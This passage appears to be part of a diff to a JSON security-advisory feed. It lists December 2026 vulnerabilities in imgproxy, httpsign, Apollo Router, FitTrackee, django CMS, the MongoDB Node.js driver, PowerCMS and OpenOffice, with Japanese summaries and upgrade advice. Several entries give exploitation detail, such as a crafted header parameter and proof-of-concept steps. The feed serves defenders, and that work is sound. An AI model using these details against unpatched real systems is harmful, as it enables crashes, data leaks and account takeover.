+      "title": "imgproxy: custom BMP loader heap buffer overflow causes remote process crash",
+      "description": "The decoder accepts arbitrary BMP bit depths for uncompressed `BI_RGB` input, routes every value greater than or equal to 24 through its 24/32-bit row generator, allocates a row buffer sized for at most four bytes per pixel, and then reads a row sized from the attacker-controlled bit depth. The inconsistent allocation and read invariants allow source-image bytes to be written beyond the native heap allocation. There is a memory-safety defect by compiling the exact v4.0.11 loader with AddressSanitizer. At width 512, a valid 32-bpp BMP uses a 2,052-byte row buffer, reads 2,048 bytes, and completes normally. A matched 40-bpp input retains the same 2,052-byte allocation but performs a 2,560-byte write. ASan reports a 508-byte heap-buffer-overflow at the first byte after the allocation. The terminal availability impact was reproduced using the immutable official v4.0.11 container image and its documented HTTP processing route. One request for a crafted 65535-bpp BMP caused a fatal `SIGSEGV` in `runtime.memmove`, with the stack continuing through `AsyncBuffer.ReadAt` and `vips.imgproxyReaderRead`. The entire imgproxy process exited with status 2; both `/health` and processing of a safe image became unavailable. Restarting the same container restored normal processing. No live or third-party system was tested. The overwrite bytes and length are attacker controlled. Two bounded, non-weaponized canonical-marker experiments against the unmodified official image did not demonstrate atta…",
+      "severity": "high",
+      "cvss": 7.5,
+      "cves": [
+        "CVE-2026-115581"
+      ],
+      "products": [
+        "go:github.com/imgproxy/imgproxy/v4"
+      ],
+      "published": "2026-12-09T22:06:33Z",
+      "url": "https://github.com/advisories/GHSA-55vq-g34m-xp8f",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "go",
+            "name": "github.com/imgproxy/imgproxy/v4",
+            "vulnerable": ">= 4.0.0, <= 4.0.11",
+            "patched": "4.0.12"
+          }
+        ],
+        "cwes": [
+          "CWE-122",
+          "CWE-787"
+        ],
+        "epss": {
+          "cve": "CVE-2026-115581",
+          "score": 0.00725,
+          "percentile": 0.55706,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "imgproxy の BMP ローダーのヒープバッファオーバーフロー",
+        "summary_ja": "独自の BMP ローダーが、任意のビット深度を受け付けながら行バッファを最大 4 バイト/ピクセルで確保するため、ヒープバッファオーバーフローが起きます。細工した BMP でプロセスをリモートからクラッシュさせられます。CVSS 7.5 です。",
+        "affected_ja": "go の github.com/imgproxy/imgproxy/v4 4.0.0 以上 4.0.11 以下",
+        "action_ja": "4.0.12 以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-115581"
+    },
+    {
+      "id": "GHSA-6wwm-chj6-h3p2",
+      "source": "ghsa",
+      "title": "httpsign: Remote unauthenticated panic in VerifyRequest/VerifyResponse via crafted Signature-Input component parameters",
+      "description": "### Summary `httpsign` parses the client-supplied `Signature-Input` header as an RFC 8941 inner list and later iterates the attacker's component list to build the signature base. Several `field` accessors (`associatedRequest`, `structuredField`, `binarySequence`, `trailer`, `optional`) perform unchecked `v.(bool)` type assertions on component parameters. Because RFC 8941 permits any bare-item type as a parameter value, a single crafted component such as `\"x\";req=1` causes an `interface conversion` panic inside `VerifyRequest`/`VerifyResponse` before any cryptographic check is reached. A remote, unauthenticated attacker can crash any process that calls these functions outside a panic-recovering goroutine — including the library's own `Client`. ### Details **Affected versions:** ` ` and any `Signature: sig1=:AAAA:`. 2. `extractSignatureFields` → `parseSignatureInput` decodes the inner list; the second item is stored as a `field` whose `req` param has value `int64(1)`. 3. `psiSig.fields.contains(&filtered)` passes because the verifier's required components (e.g. `\"@method\"`) are present. 4. `applyVerificationPolicy` passes because `created` is fresh (default policy). 5. `generateSignatureBase` iterates `psiSig.fields`; on the second item it calls `c.associatedRequest()` → `v.(bool)` on `int64(1)` → **panic: interface conversion: interface {} is int64, not bool**. The panic occurs before `verifySignature`, so no key knowledge is required. Note: earlier versions of the library add…",
+      "severity": "high",
+      "cvss": 7.5,
+      "cves": [
+        "CVE-2026-73859"
+      ],
+      "products": [
+        "go:github.com/yaronf/httpsign"
+      ],
+      "published": "2026-12-09T19:24:51Z",
+      "url": "https://github.com/advisories/GHSA-6wwm-chj6-h3p2",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "go",
+            "name": "github.com/yaronf/httpsign",
+            "vulnerable": "<= 0.5.1",
+            "patched": "0.5.2"
+          }
+        ],
+        "cwes": [
+          "CWE-20",
+          "CWE-248",
+          "CWE-704"
+        ],
+        "epss": {
+          "cve": "CVE-2026-73859",
+          "score": 0.00458,
+          "percentile": 0.41517,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "httpsign の細工した Signature-Input による panic",
+        "summary_ja": "クライアントが送る Signature-Input ヘッダの構成要素パラメータに対し、型アサーションを検査せずに行うため、認証なしのリモート攻撃者が VerifyRequest/VerifyResponse で panic を起こせます。サービス拒否につながります。CVSS 7.5 です。",
+        "affected_ja": "go の github.com/yaronf/httpsign 0.5.1 以下",
+        "action_ja": "0.5.2 以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-73859"
+    },
+    {
+      "id": "GHSA-m5q4-q9rr-m3vr",
+      "source": "ghsa",
+      "title": "Apollo Router Demand Control Vulnerable to Cost-Limit Bypass via Negative and Oversized List Sizes",
+      "description": "## Summary A vulnerability in Apollo Router allowed certain operations to bypass configured demand control cost limits. A client-supplied `@listSize` slicing argument provided as a negative value — and, separately, a configured list size exceeding the signed 32-bit integer range — could drive an operation's estimated cost negative, letting operations that should exceed a configured maximum cost pass enforcement. ## Details Demand control estimates an operation's cost before execution and, in enforce mode, rejects operations whose estimated cost exceeds a configured maximum. The `@listSize` directive's slicing arguments (for example `first`) are read from the client's operation to size list fields when estimating cost. Negative slicing values were used unchanged, producing a negative contribution to the estimate. Because the costs of sibling fields are summed, a negative-sized selection could offset the cost of an otherwise-expensive operation and bring the total estimate below the configured maximum, while the expensive portion of the operation still executed. Separately, a configured `list_size` above the signed 32-bit integer range could wrap to a negative value with the same effect. ## Who Is Impacted Operators using Apollo Router demand control in enforce mode. Demand control is opt-in; operators who have not enabled it are not affected. ## Fix List sizes are now bounded to non-negative values before cost is computed: negative slicing arguments are clamped to zero, and co…",
+      "severity": "high",
+      "cvss": 7.5,
+      "cves": [
+        "CVE-2026-102285"
+      ],
+      "products": [
+        "rust:apollo-router",
+        "rust:apollo-router"
+      ],
+      "published": "2026-12-09T19:36:25Z",
+      "url": "https://github.com/advisories/GHSA-m5q4-q9rr-m3vr",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "rust",
+            "name": "apollo-router",
+            "vulnerable": ">= 2.11.0, < 2.16.1",
+            "patched": "2.16.1"
+          },
+          {
+            "ecosystem": "rust",
+            "name": "apollo-router",
+            "vulnerable": ">= 2.0.0, < 2.10.5",
+            "patched": "2.10.5"
+          }
+        ],
+        "cwes": [
+          "CWE-1284"
+        ],
+        "epss": {
+          "cve": "CVE-2026-102285",
+          "score": 0.00448,
+          "percentile": 0.40775,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "Apollo Router のデマンドコントロールのコスト上限バイパス",
+        "summary_ja": "@listSize の slicing 引数に負の値を指定する、または設定したリストサイズが符号付き 32 ビット整数の範囲を超えると、推定コストが負になり、設定したコスト上限を回避できます。CVSS 7.5 です。",
+        "affected_ja": "rust の apollo-router 2.11.0 以上 2.16.1 未満、および 2.0.0 以上 2.10.5 未満",
+        "action_ja": "2.16.1(2.11 系以降)または 2.10.5(旧系統)以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-102285"
+    },
+    {
+      "id": "GHSA-ccv3-xq4j-5gw7",
+      "source": "ghsa",
+      "title": "FitTrackee: Map/route privacy bypass: precise GPS coordinates of a private route exposed via the chart_data API",
+      "description": "### Summary FitTrackee lets a workout owner set independent visibility for the route map (`map_visibility`) and the performance charts (`analysis_visibility`), and is explicitly designed to allow the map to be stricter than the analysis (e.g. \"share my charts publicly, but keep my route private\" — the standard way to hide a home address). The `chart_data` API returns the full latitude/longitude of every GPS track point but authorizes the request against `analysis_visibility` only. Anyone who can see the analysis — including unauthenticated users when analysis is public — can therefore download the complete, precise GPS route of a workout whose map the owner set to private. The map-privacy control is fully bypassed. The sibling route-geometry endpoint (`geojson`) is correctly gated on `map_visibility`, confirming coordinate data is intended to require map visibility. ### Details `get_workout_data()` in `fittrackee/workouts/workouts.py` (~line 1503) selects the visibility gate by data type: `chart_data` is checked against `calculated_analysis_visibility`, while `geojson` is checked against `calculated_map_visibility`. However, the chart payload built by `get_chart_data_from_segment_points()` in `fittrackee/workouts/utils/geometry.py` (~line 83) always emits `latitude` and `longitude` for every point, with no map-visibility check. The visibility model (`fittrackee/workouts/models.py`) derives `calculated_map_visibility` from `map_visibility` bounded by `analysis_visibility`, so …",
+      "severity": "high",
+      "cvss": 7.5,
+      "cves": [
+        "CVE-2026-77479"
+      ],
+      "products": [
+        "pip:fittrackee"
+      ],
+      "published": "2026-12-09T19:25:49Z",
+      "url": "https://github.com/advisories/GHSA-ccv3-xq4j-5gw7",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "pip",
+            "name": "fittrackee",
+            "vulnerable": "<= 1.3.2",
+            "patched": "1.3.3"
+          }
+        ],
+        "cwes": [
+          "CWE-863"
+        ],
+        "epss": {
+          "cve": "CVE-2026-77479",
+          "score": 0.00368,
+          "percentile": 0.32675,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "FitTrackee の非公開ルートの GPS 座標漏えい",
+        "summary_ja": "chart_data API 経由で、非公開に設定したルートの正確な GPS 座標を取得でき、地図の公開設定を回避できます。自宅の位置などが知られる恐れがあります。CVSS 7.5 です。",
+        "affected_ja": "pip パッケージ fittrackee 1.3.2 以下",
+        "action_ja": "1.3.3 以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-77479"
+    },
+    {
+      "id": "GHSA-vwcw-r26r-22cc",
+      "source": "ghsa",
+      "title": "Delegated django CMS administrators can take over superuser accounts",
+      "description": "## Summary When the CMS permission system is enabled (`CMS_PERMISSION = True`), a staff user who has been delegated user management rights can change the password of a **superuser** account through the \"Users (page)\" admin, and then log in as that superuser. This converts a scoped, delegated administrator into a full site administrator. ## Details django-cms builds a delegation hierarchy on top of Django's admin. `PageUserAdmin` restricts what a delegated administrator may see and do to the set of *subordinate* users returned by `cms.utils.permissions.get_subordinate_users()`. That function had no notion of superusers being off-limits. At the top of the hierarchy it returned every user in the system: ```python # cms/utils/permissions.py (before the fix) if user_level == ROOT_USER_LEVEL: return get_user_model().objects.all() # includes superusers ``` `ROOT_USER_LEVEL` is reached by any user holding a `GlobalPagePermission` with `can_change_permissions=True` — not just superusers (`get_user_permission_level()`, `cms/utils/permissions.py`). `PageUserAdmin.get_queryset()` filters on that set, so superuser `PageUser` records appeared in the changelist and were resolvable by `get_object()`. `PageUserAdmin` did guard the *edit form*: `get_readonly_fields()` adds `is_superuser` to the read-only fields for non-superusers, so a delegated administrator could not grant themselves the superuser flag. But Django's `UserAdmin.user_change_password()` is a separate endpoint (` /password/`) wh…",
+      "severity": "high",
+      "cvss": 7.2,
+      "cves": [],
+      "products": [
+        "pip:django-cms",
+        "pip:django-cms"
+      ],
+      "published": "2026-12-09T00:46:30Z",
+      "url": "https://github.com/advisories/GHSA-vwcw-r26r-22cc",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "pip",
+            "name": "django-cms",
+            "vulnerable": ">= 3.0, < 5.0.10",
+            "patched": "5.0.10"
+          },
+          {
+            "ecosystem": "pip",
+            "name": "django-cms",
+            "vulnerable": ">= 5.1.0, < 5.1.1",
+            "patched": "5.1.1"
+          }
+        ],
+        "cwes": [
+          "CWE-269"
+        ]
+      },
+      "summary": {
+        "title_ja": "django CMS の委任管理者によるスーパーユーザー乗っ取り",
+        "summary_ja": "CMS_PERMISSION = True の場合、ユーザー管理権限を委任されたスタッフが、「Users (page)」管理画面でスーパーユーザーのパスワードを変更し、そのアカウントでログインできます。CVSS 7.2 です。",
+        "affected_ja": "pip の django-cms 3.0 以上 5.0.10 未満、および 5.1.0 以上 5.1.1 未満",
+        "action_ja": "5.0.10 または 5.1.1 以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "GHSA-vwcw-r26r-22cc"
+    },
+    {
+      "id": "GHSA-79vf-xh44-8cpm",
+      "source": "ghsa",
+      "title": "django CMS allows staff users to disclose restricted plugin content via an unscoped parent lookup",
+      "description": "### Summary A staff user with permission to edit a single placeholder can read the rendered content of any plugin in the installation, including plugins on pages and in clipboards they have no permission for. The same request also creates a plugin whose parent lies outside its own placeholder, corrupting the plugin tree. ### Details The `move-plugin` admin endpoint accepts a client-supplied `plugin_parent`. That id was resolved against the target placeholder only on the *move* path; the *paste* (`move_a_copy`) and *cut* paths fell through to an unscoped lookup: ```python if move_a_plugin: target_parent = get_object_or_404( CMSPlugin, pk=parent_id, language=target_language, placeholder=target_pl, ) else: target_parent = get_object_or_404(CMSPlugin, pk=parent_id) # any plugin ``` `_paste_plugin()` checks the source placeholder, the target placeholder and `target_placeholder.check_source()`. None of these covers the *parent's* placeholder, and `check_source()` is not a page-permission gate in any case: `PageContent.placeholders` is declared as a plain `PlaceholderRelationField()` with no checks, so it returns `True` for every page placeholder. `copy_plugins_to_placeholder()` then writes the copy with `placeholder = ` but `parent = `. The view finishes by rendering the response from the new plugin's parent: ```python root = (new_plugin.parent or new_plugin) new_plugins = [root] + list(root.get_descendants()) data = get_plugin_tree(request, new_plugins, target_plugin=new_plugins[0…",
+      "severity": "high",
+      "cvss": 7.1,
+      "cves": [],
+      "products": [
+        "pip:django-cms",
+        "pip:django-cms"
+      ],
+      "published": "2026-12-09T00:34:22Z",
+      "url": "https://github.com/advisories/GHSA-79vf-xh44-8cpm",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "pip",
+            "name": "django-cms",
+            "vulnerable": ">= 5.0.0a1, < 5.0.12",
+            "patched": "5.0.12"
+          },
+          {
+            "ecosystem": "pip",
+            "name": "django-cms",
+            "vulnerable": ">= 5.1.0.dev1, < 5.1.3",
+            "patched": "5.1.3"
+          }
+        ],
+        "cwes": [
+          "CWE-200",
+          "CWE-639",
+          "CWE-863"
+        ]
+      },
+      "summary": {
+        "title_ja": "django CMS のプラグイン内容の不正閲覧",
+        "summary_ja": "単一のプレースホルダーの編集権限を持つスタッフが、権限のないページやクリップボード上のプラグインを含め、すべてのプラグインの描画内容を読み取れます。プラグインツリーも破損します。CVSS 7.1 です。",
+        "affected_ja": "pip の django-cms 5.0.0a1 以上 5.0.12 未満、および 5.1.0.dev1 以上 5.1.3 未満",
+        "action_ja": "5.0.12 または 5.1.3 以上に更新してください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "GHSA-79vf-xh44-8cpm"
+    },
+    {
+      "id": "GHSA-77w5-j825-v4qm",
+      "source": "ghsa",
+      "title": "MongoDB Node.js driver timeout can expose other users’ database replies",
+      "description": "### Impact Applications that set `timeoutMS` (the experimental Client-Side Operation Timeout feature) are affected. If a write uses almost all of its `timeoutMS` budget on a slow link to the database, the driver throws `MongoOperationTimeoutError` after the command was already sent, but in versions >= 6.11.0 through = 7.0.0 through < 7.8.0 it did not close the connection. The connection returned to the pool with the server's reply unread, so later operations on it received the previous operation's reply, with no error. In a multi-user application this can expose one user's data to another. Applications that never set `timeoutMS` are **not** affected. ### Workarounds Do not pass `timeoutMS` anywhere (client options, connection string, `Db`, `Collection`, etc.). The only other mitigation is upgrading to v7.8.0 (for users on 7.x) or v6.22.0 (for users on 6.x), where `timeoutMS` is deprecated and has no effect. ### Proof of Concept 1. Create a client with `timeoutMS` set and `maxPoolSize: 1`. 2. Add latency between the application and the database so the driver measures a round-trip time above 0. 3. Run a write that uses nearly all of the `timeoutMS` budget. It fails with `MongoOperationTimeoutError: Server roundtrip time is greater than the time remaining`. 4. Run another operation. On an affected version it receives the reply to the earlier write. 5. On v7.8.0 `timeoutMS` is ignored, so each operation receives its own reply.",
+      "severity": "high",
+      "cvss": null,
+      "cves": [
+        "CVE-2026-119179"
+      ],
+      "products": [
+        "npm:mongodb",
+        "npm:mongodb"
+      ],
+      "published": "2026-12-08T23:19:11Z",
+      "url": "https://github.com/advisories/GHSA-77w5-j825-v4qm",
+      "extra": {
+        "packages": [
+          {
+            "ecosystem": "npm",
+            "name": "mongodb",
+            "vulnerable": ">= 6.11.0, < 6.22.0",
+            "patched": "6.22.0"
+          },
+          {
+            "ecosystem": "npm",
+            "name": "mongodb",
+            "vulnerable": ">= 7.0.0, < 7.8.0",
+            "patched": "7.8.0"
+          }
+        ],
+        "cwes": [
+          "CWE-226"
+        ],
+        "epss": {
+          "cve": "CVE-2026-119179",
+          "score": 0.00347,
+          "percentile": 0.30295,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "title_ja": "MongoDB Node.js ドライバのタイムアウト時の他ユーザー応答漏えい",
+        "summary_ja": "timeoutMS を設定している場合、書き込みがタイムアウトしても接続が閉じられず、未読の応答が残ったままプールに戻ります。後続の操作が前の操作の応答を受け取り、マルチユーザーのアプリでは他のユーザーのデータが漏れる可能性があります。timeoutMS を使わなければ影響はありません。",
+        "affected_ja": "npm パッケージ mongodb 6.11.0 以上 6.22.0 未満、および 7.0.0 以上 7.8.0 未満(timeoutMS 使用時)",
+        "action_ja": "6.22.0 または 7.8.0 以上に更新してください。更新まで timeoutMS を指定しないでください。",
+        "priority": "高",
+        "generated": true
+      },
+      "_entry": "CVE-2026-119179"
+    },
+    {
+      "id": "JVNDB-2026-000194",
+      "source": "jvn",
+      "title": "PowerCMSにおけるOSコマンドインジェクションの脆弱性",
+      "description": "アルファサード株式会社が提供するPowerCMSには、次の脆弱性が存在します。 mt-wizard.cgiにおけるOSコマンドインジェクション（CWE-78）- CVE-2026-125615 この脆弱性情報は、製品利用者への周知を目的に、開発者がJPCERT/CCに報告し、JPCERT/CCが開発者との調整を行いました。",
+      "severity": "critical",
+      "cvss": 9.8,
+      "cves": [
+        "CVE-2026-125615"
+      ],
+      "products": [
+        "アルファサード株式会社 PowerCMS"
+      ],
+      "published": "2026-12-09T14:04:00+09:00",
+      "url": "https://jvndb.jvn.jp/ja/contents/2026/JVNDB-2026-000194.html",
+      "extra": {
+        "cvss_vector": "CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H",
+        "jpcert": true,
+        "epss": {
+          "cve": "CVE-2026-125615",
+          "score": 0.1016,
+          "percentile": 0.95832,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "priority": "緊急",
+        "title_ja": "PowerCMSにおけるOSコマンドインジェクションの脆弱性"
+      },
+      "_followup": {
+        "date": "2026-12-01",
+        "key": "CVE-2026-125615",
+        "cve": "CVE-2026-125615"
+      }
+    },
+    {
+      "id": "JVNDB-2026-000192",
+      "source": "jvn",
+      "title": "Apache OpenOfficeのインストーラにおけるDLL読み込みに関する脆弱性",
+      "description": "Apache OpenOfficeのインストーラには、DLLを読み込む際の検索パスに問題があり、同一ディレクトリに存在する特定のDLLを読み込んでしまう次の脆弱性が存在します。 ファイル検索パスの制御不備（CWE-427）- CVE-2026-59264 この脆弱性情報は、情報セキュリティ早期警戒パートナーシップに基づき下記の方がIPAに報告し、JPCERT/CCが開発者との調整を行いました。 報告者：GMOサイバーセキュリティ byイエラエ株式会社 松本 一真 氏",
+      "severity": "high",
+      "cvss": 7.8,
+      "cves": [
+        "CVE-2026-59264"
+      ],
+      "products": [
+        "Apache Software Foundation Apache OpenOffice"
+      ],
+      "published": "2026-12-09T12:06:00+09:00",
+      "url": "https://jvndb.jvn.jp/ja/contents/2026/JVNDB-2026-000192.html",
+      "extra": {
+        "cvss_vector": "CVSS:3.0/AV:L/AC:L/PR:N/UI:R/S:U/C:H/I:H/A:H",
+        "jpcert": true,
+        "epss": {
+          "cve": "CVE-2026-59264",
+          "score": 0.00215,
+          "percentile": 0.1243,
+          "date": "2026-12-09"
+        }
+      },
+      "summary": {
+        "priority": "高",
+        "title_ja": "Apache OpenOfficeのインストーラにおけるDLL読み込みに関する脆弱性"
+      },
+      "_followup": {
+        "date": "2026-11-06",
+        "key": "CVE-2026-59264",
+        "cve": "CVE-2026-59264"
+      }
+    },
+    {
+      "id": "EPSS:CVE-2026-125615:2026-12-10",
+      "source": "epss",
+      "title": "EPSS が 10.2%（上位 4%）に上昇（10% 以上）",
+      "description": "",
+      "severity": null,
+      "cvss": null,
+      "cves": [
+        "CVE-2026-125615"
+      ],
+      "products": [],
+      "published": "2026-12-09",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-125615",
+      "extra": {
+        "epss": {
+          "cve": "CVE-2026-125615",
+          "score": 0.1016,
+          "percentile": 0.95832,
+          "date": "2026-12-09"
+        },
+        "level": 1,
+        "priority_from": "緊急",
+        "priority_to": "緊急"
+      },
+      "summary": {
+        "priority": "緊急",
+        "title_ja": "EPSS が 10.2%（上位 4%）に上昇（10% 以上）"
+      },
+      "_followup": {
+        "date": "2026-12-01",
+        "key": "CVE-2026-125615",
+        "cve": "CVE-2026-125615"
+      }
+    }
+  ],
+  "overflow_items": []
+}
